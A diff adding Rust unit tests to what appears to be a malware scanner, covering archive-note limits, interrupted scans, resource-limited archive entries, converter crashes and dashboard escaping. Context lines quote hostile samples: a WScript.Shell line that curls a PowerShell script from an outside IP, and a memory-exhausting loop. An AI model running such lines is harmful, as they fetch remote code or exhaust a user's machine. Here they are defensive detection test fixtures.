+        let _ = fs::remove_dir_all(root);
+    }
+
+    #[test]
+    fn notes_about_an_archive_are_bounded_and_never_replace_a_finding() {
+        let note = |why: &str| Finding { unchecked: vec![why.into()], ..Finding::default() };
+        let mut found: Vec<Finding> = (0..3000).map(|_| note("unsupported: x")).collect();
+        found.extend((0..30).map(|_| Finding { unchecked: vec!["unsupported: x".into(), "could not be read: y".into()], ..Finding::default() }));
+        for _ in 0..3000 {
+            let mut f = note("only partly checked: z");
+            f.add(5, "bad", "");
+            found.push(f);
+        }
+        let kept = shorten(found, Path::new("a.zip"));
+        assert_eq!(kept.len(), 50 + 3 * 21);
+        assert!(kept[..50].iter().all(|f| f.score == 5));
+        let said = |text: &str| kept.iter().any(|f| f.unchecked[0].starts_with(text));
+        assert!(said("unsupported: 2980 more") && said("failed: 10 more") && said("partially scanned: 2930 more"));
+    }
+
+    #[test]
+    fn interrupted_scans_mark_every_unfinished_file_not_scanned() {
+        let files = vec![PathBuf::from("checked.txt"), PathBuf::from("pending.txt")];
+        let completed = [AtomicBool::new(true), AtomicBool::new(false)];
+        let pending = interrupted_items(&files, &completed);
+        assert_eq!(pending.len(), 1);
+        assert_eq!(pending[0].0, "pending.txt");
+        assert_eq!(issue_key(&pending[0].1), "not_scanned");
+        assert_eq!(exit_code(false, !pending.is_empty()), 3);
+    }
+
+    #[test]
+    fn archive_entry_truncated_by_resource_limits_is_partial() {
+        let dir = temp_dir("entry-limit");
+        let bytes = AtomicU64::new(0);
+        let mut unzip = Unzip {
+            dir: dir.clone(),
+            max_depth: ZIP_DEPTH,
+            too_deep: false,
+            files: 0,
+            budget: MAX_UNPACKED,
+            passwords: Vec::new(),
+            tries: 0,
+            sandbox: false,
+            bytes: &bytes,
+            found: Vec::new(),
+        };
+        let mut contents = Contents::default();
+        unzip.one(&mut contents, "notes.txt", b"short", false, Some(5000));
+        assert!(contents.hits.iter().any(|(f, _)| f.unchecked.iter().any(|why| why.starts_with("only partly checked:"))));
+        assert!(contents.hits.iter().all(|(f, _)| f.score == 0), "resource limits must not create a malware finding");
+        let _ = fs::remove_dir_all(dir);
+    }
 
     fn temp_dir(test: &str) -> PathBuf {
         let dir = env::temp_dir().join(format!("fangscan-{test}-{}", std::process::id()));
@@ -2201,6 +2536,19 @@ var a = []; while (true) a.push(new Array(100000).join('x'));
     }
 
     #[test]
+    fn a_script_that_crashes_the_converter_is_not_fully_checked() {
+        let dir = temp_dir("convert-crash");
+        let script = dir.join("crash.js");
+        // TypeScript 4.9.5 throws on the second line.
+        fs::write(&script, "var s = new ActiveXObject(\"WScript.Shell\");\n#x ** if const ; await catch\n").unwrap();
+        let code = detonate(&script, "crash.js", "convert");
+        assert!(code.is_err(), "a crash passed as a conversion: {code:?}");
+        let f = scan_file(&script, true, &AtomicU64::new(0)).unwrap();
+        assert!(f.unchecked.iter().any(|u| u.contains("static checks only")), "{:?}", f.unchecked);
+        fs::remove_dir_all(&dir).unwrap();
+    }
+
+    #[test]
     fn unreadable_and_broken_files_are_reported_not_passed() {
         let dir = temp_dir("unchecked");
         let bytes = AtomicU64::new(0);
@@ -2266,10 +2614,21 @@ new ActiveXObject('WScript.Shell').Run('curl -o a.ps1 http://203.0.113.7/a.ps1')
             hash: String::new(),
             unchecked: vec!["</script>".into()],
         };
-        let html = dashboard(&[PathBuf::from("C:\\")], 1, 1, Duration::from_secs(1), &[evil], &[("</script>".into(), "</script>".into())]);
+        let html = dashboard(
+            &[PathBuf::from("C:\\")],
+            &[PathBuf::from("C:\\sample.bin")],
+            1,
+            Duration::from_secs(1),
+            &[evil],
+            &[("</script>".into(), "</script>".into())],
+        );
         let template = template();
         assert_eq!(html.to_lowercase().matches("</script").count(), template.matches("</script").count());
         assert!(!html.contains("__FANGSCAN_DATA__"));
+        assert!(html.contains("\"completeness\""));
+        assert!(html.contains("\"fully_scanned_files\":1"));
+        assert!(html.contains("\"failed\":1"));
+        assert!(html.contains("\"inspection_status\":\"failed\""));
         assert_eq!(json_str("a\"\\<\n"), r#""a\"\\\u003c\u000a""#);
 
         // Our own report is skipped by later scans, but not once anything with "<" sits in its data slot.
